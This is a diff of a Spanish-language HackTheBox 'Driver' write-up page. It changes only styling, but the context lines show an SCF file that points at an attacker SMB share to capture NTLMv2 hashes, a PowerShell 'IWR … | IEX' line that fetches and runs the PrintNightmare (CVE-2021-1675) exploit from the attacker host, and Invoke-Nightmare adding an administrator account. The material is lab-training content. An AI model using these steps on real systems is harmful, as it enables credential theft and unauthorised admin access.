@@ -2,7 +2,6 @@
 <html>
   <head>
   <meta charset="utf-8">
-  <script>try{if(sessionStorage.getItem("intro-vista"))document.documentElement.classList.add("sin-intro");sessionStorage.setItem("intro-vista","1")}catch(e){}</script>
   <meta name="viewport" content="width=device-width initial-scale=1" />
   <meta http-equiv="X-UA-Compatible" content="IE=edge">
   <meta name="robots" content="noindex">
@@ -170,7 +169,7 @@ PORT     STATE SERVICE
 <a href="/hackthebox/driver/3.png" target="_blank"><div><p><img src="/hackthebox/driver/3.png"></p></div></a>
 
 <p class="plain-text">Nos dice que alguien va a <code class="language-plaintext highlighter-rouge">revisarlo</code> de forma manual, podemos crear un archivo <a href="https://pentestlab.blog/2017/12/13/smb-share-scf-file-attacks/">scf</a> para cuando alguien lo revise este cargue como <code class="language-plaintext highlighter-rouge">icono</code> un archivo almacenado en un <code class="language-plaintext highlighter-rouge">servidor smb</code> que montaremos, asi al conectarse al servicio se <code class="language-plaintext highlighter-rouge">autenticará</code> y por lo que podemos capturar el <code class="language-plaintext highlighter-rouge">hash ntlmv2</code> del usuario que lo cargue</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor codigo" data-lang="ini"><div class="highlight"><pre class="highlight">
 <code><span class="p">[</span><span class="na">Shell</span><span class="p">]
 </span><span class="o">IconFile</span><span class="p">=</span><span class="s">\\10.10.14.10\kali\pwned.ico  </span>
 </code></pre></div></div><br>
@@ -257,7 +256,7 @@ PS C:\Users\tony\Documents></span>
 <br><h3 class="post-title">Shell - Administrator</h3><br>
 
 <p class="plain-text">Si leemos el <code class="language-plaintext highlighter-rouge">historial</code> de <code class="language-plaintext highlighter-rouge">powershell</code> de nuestro usuario encontramos 3 comandos, 2 de ellos son <code class="language-plaintext highlighter-rouge">ping</code> y el otro es un comando para añadir una <code class="language-plaintext highlighter-rouge">impresora</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\tony\Documents> </span><span class="am">type</span><span class="p"> ..\AppData\Roaming\Microsoft\Windows\PowerShell\PSReadLine\ConsoleHost_history.txt  
 Add-Printer -PrinterName "RICOH_PCL6" -DriverName 'RICOH PCL6 UniversalDriver V4.23' -PortName 'lpt1:'
 
@@ -277,7 +276,7 @@ Provider: spoolsv.exe</span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Buscando vulnerabilidades para ello encontramos un exploit para el <a href="https://github.com/calebstewart/CVE-2021-1675">CVE-2021-1675</a>, aprovechamos la función <code class="language-plaintext highlighter-rouge">upload</code> de <code class="language-plaintext highlighter-rouge">evil-winrm</code> para subir el archivo <code class="language-plaintext highlighter-rouge">ps1</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\tony\Documents> </span><span class="am">upload </span><span class="p">CVE-2021-1675.ps1
 </span><span class="az">
 Info: Uploading CVE-2021-1675.ps1 to C:\Users\tony\Documents\CVE-2021-1675.ps1  
@@ -290,7 +289,7 @@ PS C:\Users\tony\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Sin embargo al intentar <code class="language-plaintext highlighter-rouge">importar</code> el script nos devuelve un <code class="language-plaintext highlighter-rouge">error</code> diciendo que por politicas la ejecución de scripts esta <code class="language-plaintext highlighter-rouge">deshabilitada</code> en el sistema</p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\tony\Documents> </span><span class="am">Import-Module</span><span class="p"> .\CVE-2021-1675.ps1
 </span><span class="ro">File C:\Users\tony\Documents\CVE-2021-1675.ps1 cannot be loaded because running scripts is disabled on this system. For more information, see about_Execution_Policies at http://go.microsoft.com/fwlink/?LinkID=135170.  
 At line:1 char:1
@@ -311,13 +310,13 @@ Serving HTTP on 0.0.0.0 port 80 (http://0.0.0.0:80/) ...  </span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Con <code class="language-plaintext highlighter-rouge">IWR</code> leemos el contenido del ps1 y lo ejecutamos con <code class="language-plaintext highlighter-rouge">IEX</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\tony\Documents> </span><span class="am">IWR </span><span class="p">10.10.14.10/CVE-2021-1675.ps1 | </span><span class="am">IEX  </span><span class="p">
 PS C:\Users\tony\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Usamos su función <code class="language-plaintext highlighter-rouge">Invoke-Nightmare</code> para crear un usuario <code class="language-plaintext highlighter-rouge">Administrador</code>, nosotros podemos definir el usuario y contraseña, en este caso usare <code class="language-plaintext highlighter-rouge">pwned:pwned</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\tony\Documents> </span><span class="am">Invoke-Nightmare </span><span class="c1">-NewUser </span><span class="p">pwned</span><span class="c1"> -NewPassword </span><span class="p">pwned
 [+] created payload at C:\Users\tony\AppData\Local\Temp\nightmare.dll
 [+] using pDriverPath = "C:\Windows\System32\DriverStore\FileRepository\ntprint.inf_amd64_f66d9eed7e835e97\Amd64\mxdwdrv.dll"  
@@ -327,7 +326,7 @@ PS C:\Users\tony\Documents></span>
 </code></pre></div></div><br>
 
 <p class="plain-text">Una vez ejecutado el exploit podemos comprobar que se creo el usuario <code class="language-plaintext highlighter-rouge">pwned</code> correctamente además que forma parte del grupo local <code class="language-plaintext highlighter-rouge">Administrators</code></p>
-<div class="language-python highlighter-rouge contenedor"><div class="highlight"><pre class="highlight">
+<div class="language-python highlighter-rouge contenedor windows"><div class="highlight"><pre class="highlight">
 <code><span class="p">PS C:\Users\tony\Documents> </span><span class="am">net </span><span class="p">user pwned
 User name                    pwned
 Full Name                    pwned
